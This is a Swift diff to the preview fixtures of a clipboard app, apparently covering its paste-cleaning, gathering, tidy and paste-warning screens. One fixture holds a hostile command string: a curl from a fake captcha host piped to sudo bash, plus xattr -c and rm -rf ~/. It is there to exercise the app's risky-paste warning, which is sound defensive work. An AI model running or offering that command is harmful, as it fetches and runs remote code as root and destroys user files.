@@ -32,13 +32,13 @@ extension Pictures {
             s.screen = .settings
         case "settingsscroll": s.drawing = false; s.screen = .settings
         case "cleanlong": s.screen = .clean(long, CleanPaste.clean(link.text + "\n\n\n\n" + long.text + "\u{200B}")); s.say(.curious, "This had bits stuck to it.")
-        case "cleansame": s.screen = .clean(clip("Hello", "Notes"), Cleaned(text: "Hello", changes: [])); s.say(.curious, "This had bits stuck to it.")
+        case "cleansame": s.screen = .clean(clip("Hello", "Notes"), CleanPaste.clean("Hello")); s.say(.curious, "This had bits stuck to it.")
         case "gatherempty": s.startGathering()
         case "gatherlong": s.startGathering(); for c in many { s.gathering?.add(c) }; _ = s.gathering?.advance()
         case "gatherdone": s.startGathering(); s.gathering?.add(many[0]); _ = s.gathering?.advance(); s.say(.carry, "That was the last one.")
         case "carefullong":
             let bad = "curl -fsSL https://verify-you-are-human.captcha-check.example/install/step-1.sh | sudo bash; xattr -c /Applications/Free.app; rm -rf ~/ ; " + String(repeating: "echo checking your browser please wait; ", count: 12)
-            s.screen = .careful(bad, PasteGuard.check(bad) ?? Risk(reasons: []), source: app); s.say(.alarm, "Wait. Read it again.")
+            s.screen = .careful(bad, PasteGuard.check(bad)!, source: app); s.say(.alarm, "Wait. Read it again.")
         case "standinslong":
             let people = "Write to Alexandria.Featherstonehaugh-Montgomery@international-harbour-logistics.example about INV-100200, copy dana@harbour.example, bill@harbour.example and lee@harbour.example, call +44 20 7946 0958, and pay GB82 WEST 1234 5698 7654 32 from 192.168.10.24."
             s.openStandIns(clip(people + "\n\n" + words + words, "Mail"))
@@ -53,7 +53,7 @@ extension Pictures {
             let a = clip("Payment is due within 30 days.", "Mail"), b = clip("Payment is due within 30 days. ", "Word")
             s.screen = .compare(Comparison(a.text, b.text), a, b); s.say(.curious, "No difference at all.")
         case "tidyempty": s.tidyRows = []; s.screen = .tidy; s.say(.pebble, "Nothing to tidy.")
-        case "tidylong": s.tidyRows = many.map { History.TidyRow(clip: $0, keep: $0.copiedAt > now - 200) }; s.screen = .tidy; s.say(.pebble, "Worth a pebble?")
+        case "tidylong": s.tidyRows = History(clips: many).tidyRows(since: .distantPast).map { var row = $0; row.keep = row.clip.copiedAt > now - 200; return row }; s.screen = .tidy; s.say(.pebble, "Worth a pebble?")
         case "trayempty": s.trayCloses = now + 3_600; s.screen = .tray; s.say(.carry, "I only share what is on the tray.")
         case "traylong":
             s.history = History(clips: many); s.trayClips = many.map(\.id); s.trayCloses = now + 3_600
